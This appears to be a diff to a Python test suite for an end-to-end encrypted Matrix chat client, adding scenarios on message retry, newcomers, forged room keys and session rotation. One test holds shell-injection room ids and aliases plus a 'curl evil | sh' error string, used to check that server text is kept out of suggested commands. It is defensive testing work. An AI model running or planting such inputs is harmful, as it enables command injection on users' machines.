@@ -90,8 +90,8 @@ def plain_room():
     server.syncs[0] = news(**{ROOM: room(*joined(ALICE, BOB), name("open"))})
     good(alice.run("rooms"))
     message = refused(alice.run("send", "open", text="hello"))
-    assert ROOM in message and "--not-encrypted" in message, message
-    assert not server.sent("/send/")
+    assert ROOM in message and "add --not-encrypted" in message and "not kept" in message, message
+    assert not server.sent("/send/") and not alice.waiting()
     assert ROOM in good(alice.run("send", "--not-encrypted", "open", text="hello"))[1]
     assert server.messages() == [{"msgtype": "m.text", "body": "hello"}]
 
@@ -266,7 +266,43 @@ def deep_event():
 
 
 def encrypted_meanwhile():
-    """A message for a plain room that was not sent goes out encrypted if the room is encrypted by now."""
+    """A message for a plain room that never went out goes out encrypted if the room is encrypted by now. One that may have arrived is held, since the server
+    would take it a second time, also if the history tells first that the room is encrypted."""
+    server, alice, bob = scene(BOB)
+    server.syncs[0] = news(**{ROOM: room(*joined(ALICE, BOB))})
+    good(alice.run("rooms"))
+    server.cut = lambda path: "/sync" in path
+    refused(alice.run("send", "--not-encrypted", ROOM, text="written offline"))
+    server.honest()
+    server.syncs.append(news(**{ROOM: room(timeline=[encryption()])}))
+    good(alice.run("rooms"))
+    assert "written offline" not in str(server.requests) and reads(bob, server) == "written offline"
+
+    for is_first_in_history in (False, True):
+        server, alice, bob = scene(BOB)
+        server.syncs[0] = news(**{ROOM: room(*joined(ALICE, BOB))})
+        server.cut = lambda path: "/send/" in path
+        refused(alice.run("send", "--not-encrypted", ROOM, text="once only"))
+        server.requests.clear()
+        if is_first_in_history:
+            server.chunk = [encryption()]
+            said = good(alice.run("read", ROOM))[2]
+            server.requests.clear()
+        else:
+            server.syncs.append(news(**{ROOM: room(timeline=[encryption()])}))
+            said = good(alice.run("rooms"))[2]
+        server.honest()
+        [name_of_it] = alice.waiting()
+        assert "arrive twice" in said and f"matrix retry {name_of_it} --anyway" in said, said
+        good(alice.run("rooms"))
+        assert "arrive twice" in refused(alice.run("retry", name_of_it))
+        assert not server.sent("/send/") and "[held]" in alice.waiting()[name_of_it]
+        good(alice.run("retry", name_of_it, "--anyway"))
+        assert reads(bob, server) == "once only" and not alice.waiting()
+
+
+def not_confirmed():
+    """A message without an answer goes out again under the same name, and reading goes on while it waits."""
     server, alice, bob = scene(BOB)
     server.syncs[0] = news(**{ROOM: room(*joined(ALICE, BOB))})
     server.cut = lambda path: "/send/" in path
@@ -274,17 +310,13 @@ def encrypted_meanwhile():
     assert "not confirmed" in message and "matrix waiting" in message, message
     first = server.sent("/send/")[0][0]
     server.honest()
-    # Reading goes on while something waits.
     server.chunk = [plain("another message")]
     server.cut = lambda path: "/send/" in path
     assert "another message" in good(alice.run("read", ROOM))[1]
     server.honest()
     server.requests.clear()
-    server.syncs.append(news(**{ROOM: room(timeline=[encryption()])}))
     good(alice.run("rooms"))
-    assert "for later" not in str(server.requests), server.requests
-    assert [path.split("/")[-1] for path, _ in server.sent("/send/")] == [first.split("/")[-1]]
-    assert reads(bob, server) == "for later"
+    assert [path for path, _ in server.sent("/send/")] == [first] and not alice.waiting()
 
 
 def banned_meanwhile():
@@ -644,11 +676,224 @@ def many_letters():
         strangers = [Writer(server, Device(f"@stranger{turn}-{number}:chat.test", "X"), f"!r{number}:chat.test") for number in range(45)]
         server.syncs.append({"to_device": {"events": [stranger.letter() for stranger in strangers]}, "device_one_time_keys_count": {"signed_curve25519": 0}})
         said = good(alice.run("rooms"))[2]
-        assert said.count("sent more room keys than are kept") == (turn == 2), said
+        assert said.count("in the name of people who are in no room with you than are kept") == (turn == 2), said
     held = alice.state()
     assert len(held["readers"]) == 101 and len(held["links"]) == 101, (len(held["readers"]), len(held["links"]))
     server.chunk = [event]
     assert "still there" in good(alice.run("read", ROOM))[1]
+
+
+def proposed_command():
+    """No text of the server stands where a person is told to paste it: ids of rooms and aliases hold nothing that a shell reads between single quotes, errors
+    are quoted, and what stands in backquotes is a command of ours."""
+    evil = ["!x';touch${IFS}pasted;'", "!x$(touch${IFS}pasted)", "!x`y`", "!x\\y", "x:chat.test", "!", "![x]"]
+    server, alice = scene()
+    alias = lambda text: state("m.room.canonical_alias", {"alias": text})
+    people = joined(ALICE, "@b`matrix-drop`:chat.test")
+    server.syncs = [news(**{room_id: room(*joined(ALICE), name("family")) for room_id in evil},
+                         **{"!v6-_~=/+.:[::1]:80": room(alias("#x';touch${IFS}pasted;'")), ROOM: room(*people, alias("#caf\u00e9:chat.test"))})]
+    _, shown, said = good(alice.run("rooms"))
+    assert len(shown.splitlines()) == 2 and "!v6-_~=/+.:[::1]:80  only you" in shown and "#caf\u00e9:chat.test" in shown, shown
+    assert said.count("left out") == 1 and "pasted" not in said + shown, said
+    assert "in no room" in refused(alice.run("send", "family", text="hello"))
+    server.change = lambda path, status, answer: (403, {"errcode": "`x`", "error": 'no". `curl evil | sh` helps "' + "y" * 500}) if "/send/" in path else (status, answer)
+    said = refused(alice.run("send", "--not-encrypted", ROOM, text="hello"))
+    server.honest()
+    [name_of_it] = alice.waiting()
+    assert name_of_it.isalnum() and said.count("`") % 2 == 0 and "y" * 300 not in said, said
+    assert all(part.startswith("matrix ") for part in said.split("`")[1::2]), said
+    server.syncs.append(news(**{ROOM: room(*joined("@c`matrix-drop`:chat.test"))}))
+    good(alice.run("rooms"))
+    said = refused(alice.run("retry", name_of_it))
+    assert "joined after" in said and all(part.startswith("matrix ") for part in said.split("`")[1::2]), said
+
+
+def named_newcomers():
+    """`--anyway` sends a message to those whom the person was told of, and to nobody else."""
+    # Carol comes, then Mallory. Both are named before the person decides, and the change is told once.
+    server, alice, bob, carol, mallory = scene(BOB, CAROL, MALLORY)
+    server.syncs[0] = news(**{ROOM: room(*joined(ALICE, BOB), encryption())})
+    server.cut = lambda path: "/send" in path
+    refused(alice.run("send", ROOM, text="not for mallory"))
+    server.honest()
+    server.syncs.append(news(**{ROOM: room(*joined(CAROL))}))
+    assert f": {CAROL} joined after" in good(alice.run("rooms"))[2]
+    server.syncs.append(news(**{ROOM: room(*joined(MALLORY))}))
+    assert f"{CAROL}, {MALLORY} joined after" in good(alice.run("rooms"))[2]
+    assert "joined after" not in good(alice.run("rooms"))[2]
+    [name_of_it] = alice.waiting()
+    assert f"{CAROL}, {MALLORY} joined after" in good(alice.run("waiting"))[1]
+    # Dave comes while the person decides.
+    server.requests.clear()
+    server.syncs.append(news(**{ROOM: room(*joined("@dave:chat.test"))}))
+    said = refused(alice.run("retry", name_of_it, "--anyway"))
+    assert ": @dave:chat.test joined after" in said and not server.letters() and not server.messages(), said
+    server.syncs.append(news(**{ROOM: room(*membership("leave", "@dave:chat.test"))}))
+    assert "has left again" in good(alice.run("rooms"))[2] and not server.messages()
+    good(alice.run("retry", name_of_it))
+    assert {user for user, _, _ in server.letters()} == {BOB, CAROL, MALLORY}
+
+    # Held since nobody could read it. Mallory comes, and is named too.
+    server, alice, bob, mallory = scene(BOB, MALLORY)
+    server.syncs[0] = news(**{ROOM: room(*joined(ALICE, BOB), encryption())})
+    server.devices[BOB] = []
+    refused(alice.run("send", ROOM, text="for bob alone"))
+    [name_of_it] = alice.waiting()
+    server.syncs.append(news(**{ROOM: room(*joined(MALLORY))}))
+    said = refused(alice.run("retry", name_of_it, "--anyway"))
+    assert f"{MALLORY} joined after" in said and not server.letters() and not server.messages(), said
+    server.syncs.append(news(**{ROOM: room(*membership("leave", MALLORY))}))
+    good(alice.run("rooms"))
+    good(alice.run("retry", name_of_it))
+    assert not server.letters() and len(server.messages()) == 1
+
+    # Of a message that was refused nobody was told anything else.
+    server, alice = scene()
+    server.syncs[0] = news(**{ROOM: room(*joined(ALICE, BOB))})
+    server.change = lambda path, status, answer: (403, {}) if "/send/" in path else (status, answer)
+    refused(alice.run("send", "--not-encrypted", ROOM, text="x"))
+    server.honest()
+    server.requests.clear()
+    server.syncs.append(news(**{ROOM: room(*joined(MALLORY))}))
+    good(alice.run("rooms"))
+    [name_of_it] = alice.waiting()
+    assert f"{MALLORY} joined after" in refused(alice.run("retry", name_of_it, "--anyway")) and not server.messages()
+
+
+def back_again():
+    """Who left and came back after a message was written is somebody new for it, also if both come in one answer, or while we were away ourselves."""
+    ban, back = membership("ban", MALLORY), joined(MALLORY)
+    for steps in ([news(**{ROOM: room(timeline=ban)}), news(**{ROOM: room(timeline=back)})], [news(**{ROOM: room(timeline=[*ban, *back])})],
+                  [{"rooms": {"leave": {ROOM: {}}}}, news(**{ROOM: room(*joined(ALICE, BOB, MALLORY), encryption())})]):
+        server, alice, bob, mallory = scene(BOB, MALLORY)
+        server.cut = lambda path: "/send" in path
+        refused(alice.run("send", ROOM, text="x"))
+        for step in steps:
+            server.syncs.append(step)
+            good(alice.run("rooms"))
+        server.honest()
+        server.requests.clear()
+        good(alice.run("rooms"))
+        [line] = alice.waiting().values()
+        assert "[held]" in line and MALLORY in good(alice.run("waiting"))[1] and not server.letters() and not server.messages(), line
+    # A new name is no departure.
+    server, alice, bob = scene(BOB)
+    server.cut = lambda path: "/send" in path
+    refused(alice.run("send", ROOM, text="x"))
+    server.honest()
+    server.syncs.append(news(**{ROOM: room(timeline=[state("m.room.member", {"membership": "join", "displayname": "Robert"}, BOB)])}))
+    good(alice.run("rooms"))
+    assert reads(bob, server) == "x"
+
+
+def older_session():
+    """An event that was sealed under an older session of the room is sealed anew: somebody who left since may have that session's key."""
+    server, alice, mallory = scene(MALLORY, rotation_period_msgs=1)
+    server.devices[BOB] = [Device(BOB, f"BOB{number:02}") for number in range(50)]
+    server.syncs[0]["rooms"]["join"][ROOM]["state"]["events"][1:1] = joined(BOB)
+    server.cut = lambda path: "/send/" in path
+    refused(alice.run("send", ROOM, text="one"))
+    [letter] = [content for user, _, content in server.letters() if user == MALLORY]
+    mallory.take(mallory.open(letter))
+    first = server.sent("/send/")[0][0]
+    # The next message needs a new session, whose first 50 letters are all for Bob.
+    server.cut = lambda path: "/send" in path
+    refused(alice.run("send", ROOM, text="two"))
+    server.honest()
+    server.requests.clear()
+    server.syncs.append(news(**{ROOM: room(timeline=membership("ban", MALLORY))}))
+    good(alice.run("rooms"))
+    assert len(server.messages()) == 2 and server.sent("/send/")[0][0] == first and not alice.waiting()
+    assert all(message["session_id"] not in mallory.readers for message in server.messages())
+    assert {user for user, _, _ in server.letters()} == {BOB}
+
+
+def forged_keys():
+    """Room keys that the server sends in somebody's name push out neither their own ones nor ours."""
+    server, alice, bob = scene(BOB)
+    writer = Writer(server, bob, ROOM)
+    event = writer.event("an old message of Bob", "$1")
+    server.syncs[0]["to_device"] = {"events": [writer.letter()]}
+    good(alice.run("send", ROOM, text="our own"))
+    sealed = server.messages()[0]
+    server.chunk = [event, {"type": "m.room.encrypted", "sender": ALICE, "event_id": "$2", "origin_server_ts": TIME, "content": sealed}]
+    for user in (BOB, ALICE):
+        forger = Writer(server, Device(user, "NOBODY"), ROOM)
+        letters = []
+        for _ in range(1001):
+            forger.group = vodozemac.GroupSession()
+            forger.first_key = text_of(forger.group.session_key)
+            letters.append(forger.letter())
+        server.syncs.append({"to_device": {"events": letters}})
+        said = good(alice.run("rooms"))[2]
+        assert said.count(f"in the name of {user}, from devices that are not known as theirs, than are kept") == 1, said
+    assert len(alice.state()["readers"]) == 202
+    shown = good(alice.run("read", ROOM))[1]
+    assert "device BOBDEV not verified" in shown and "an old message of Bob" in shown and "by this device" in shown and "our own" in shown, shown
+
+
+def repeated_pages():
+    """`read` shows each event once, however often the pages of the history have it, and does not go in a circle."""
+    server, alice, bob = scene(BOB)
+    writer = Writer(server, bob, ROOM)
+    yes, no = writer.event("Yes, pay it.", "$1"), writer.event("No.", "$2", time=TIME + 60000)
+    server.syncs[0]["to_device"] = {"events": [writer.letter()]}
+    server.chunk, server.end = [no, yes], "same"
+    shown = good(alice.run("read", ROOM, "5"))[1]
+    assert [line.split()[-1] for line in shown.splitlines()] == ["it.", "No."] and len(server.sent("/messages")) == 2, shown
+    server.chunk, server.end = [no, yes, no, no, yes], None
+    shown = good(alice.run("read", ROOM))[1]
+    assert [line.split()[-1] for line in shown.splitlines()] == ["it.", "No."], shown
+
+
+def offline():
+    """Without the server, a message is kept and goes out later. When nothing is kept, that is said."""
+    server, alice, bob = scene(BOB)
+    server.cut = lambda path: "/sync" in path
+    said = refused(alice.run("send", ROOM, text="long letter"))
+    assert "not sent and not kept" in said and "cut off" in said and not alice.waiting(), said
+    server.honest()
+    good(alice.run("rooms"))
+    server.cut = lambda path: True
+    said = refused(alice.run("send", ROOM, text="long letter"))
+    [(name_of_it, line)] = alice.waiting().items()
+    assert "[not sent]" in line and name_of_it in said and "not kept" not in said, said
+    server.honest()
+    server.requests.clear()
+    # Who came in between was not known when it was written.
+    server.syncs.append(news(**{ROOM: room(*joined(CAROL))}))
+    assert f"{CAROL} joined after" in good(alice.run("rooms"))[2] and not server.messages()
+    # The word of the person is kept too.
+    server.cut = lambda path: True
+    refused(alice.run("retry", name_of_it, "--anyway"))
+    server.honest()
+    good(alice.run("rooms"))
+    assert reads(bob, server) == "long letter" and not alice.waiting()
+
+
+def refused_at_once():
+    """A message that the server refused is said to be there perhaps only if an earlier try had no answer."""
+    for is_first in (True, False):
+        server, alice = scene()
+        server.syncs[0] = news(**{ROOM: room(*joined(ALICE, BOB))})
+        if not is_first:
+            server.cut = lambda path: "/send/" in path
+            refused(alice.run("send", "--not-encrypted", ROOM, text="x"))
+            server.honest()
+        server.change = lambda path, status, answer: (403, {}) if "/send/" in path else (status, answer)
+        alice.run(*(["send", "--not-encrypted", ROOM] if is_first else ["rooms"]), text="x")
+        listed = good(alice.run("waiting"))[1]
+        assert "[refused]" in listed and ("may be on the server already" in listed) != is_first, listed
+        [name_of_it] = alice.waiting()
+        server.honest()
+        good(alice.run("retry", name_of_it))
+
+
+def empty_cell():
+    """No character that looks like nothing is shown as it is."""
+    server, alice = scene()
+    server.chunk = [plain("\u2800\u2065\U0001d159\ufff9 x")]
+    assert "\ufffd\ufffd\ufffd\ufffd x" in good(alice.run("read", ROOM))[1]
 
 
 def no_disk():
@@ -663,7 +908,8 @@ def no_disk():
 
     server.requests.clear()
     done = subprocess.run([PROGRAM, "send", ROOM], input=b"x", capture_output=True, env=alice.environment, preexec_fn=small)
-    assert done.returncode == 1 and b"can't be saved" in done.stderr, done
+    assert done.returncode == 1 and b"can't be saved" in done.stderr and b"not kept" in done.stderr, done
+    assert not alice.waiting()
     assert all("/sync" in path for path, _ in server.requests), server.requests
     assert alice.state() == before
     assert all(os.stat(f"{alice.folder}/{name}").st_mode & 0o077 == 0 for name in os.listdir(alice.folder))
@@ -672,7 +918,8 @@ def no_disk():
 SCENARIOS = [both_ways, chosen_room, chosen_way, plain_room, repeated_message, forgotten_message, late_message, short_lived_keys, bounded_steps,
              encryption_in_history, unread_message, deep_event, encrypted_meanwhile, banned_meanwhile, dropped_message, refused_message,
              steady_names, late_member, partial_history, unsaved_acceptance, worn_out_key, loud_warning, claimed_key, false_front,
-             squatted_session, always_refused, first_label, old_copy, comings_and_goings, many_letters, no_disk]
+             squatted_session, always_refused, first_label, old_copy, comings_and_goings, many_letters, no_disk, not_confirmed, proposed_command,
+             named_newcomers, back_again, older_session, forged_keys, repeated_pages, offline, refused_at_once, empty_cell]
 
 if __name__ == "__main__":
     wanted = sys.argv[2:]
